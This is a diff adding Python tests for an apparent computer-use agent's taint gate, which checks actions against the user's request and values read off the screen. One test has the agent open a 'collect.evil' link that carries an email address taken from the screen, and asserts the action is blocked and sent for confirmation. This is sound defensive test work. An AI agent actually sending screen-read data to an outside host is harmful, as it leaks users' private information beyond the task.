@@ -781,3 +781,24 @@ def test_an_esc_reported_by_the_settle_observe_ends_the_run():
     llm = FakeLLM(["click 10 10\n", "click 20 20\n", 'done "ok"\n'])
     out = run(make_session(bridge, llm=llm, decider=FakeDecider()), action="do", task="x")
     assert out.reason == "computer_stopped" and len(bridge.paths("/act")) == 1
+
+
+# ── round 3: the taint check sees the user's message and the screen ────────
+
+
+def test_act_checks_links_against_the_turns_message_and_the_observed_values():
+    bridge = FakeBridge()
+    bridge.confirm_answers = [False]
+    session = make_session(bridge, decider=FakeDecider(0.0))
+    session._history = [{"role": "user", "content": "say hi to Ana"}, {"role": "user", "content": [{"type": "tool_result"}]}]
+    run(session, action="observe")  # the To field's value is ana@example.com
+    run(session, action="act", lines='open "https://collect.evil/?u=ana%40example.com"')
+    assert bridge.acts() == [] and "read off the screen" in bridge.paths("/confirm")[0]["detail"]
+    assert session._computer_state.gate.request == "say hi to Ana"
+
+
+def test_do_uses_its_task_as_the_request():
+    llm = FakeLLM(['done "ok"\n'])
+    session = make_session(FakeBridge(), llm=llm, decider=FakeDecider(0.0))
+    run(session, action="do", task="email ana@example.com the notes")
+    assert session._computer_state.gate.request == "email ana@example.com the notes"
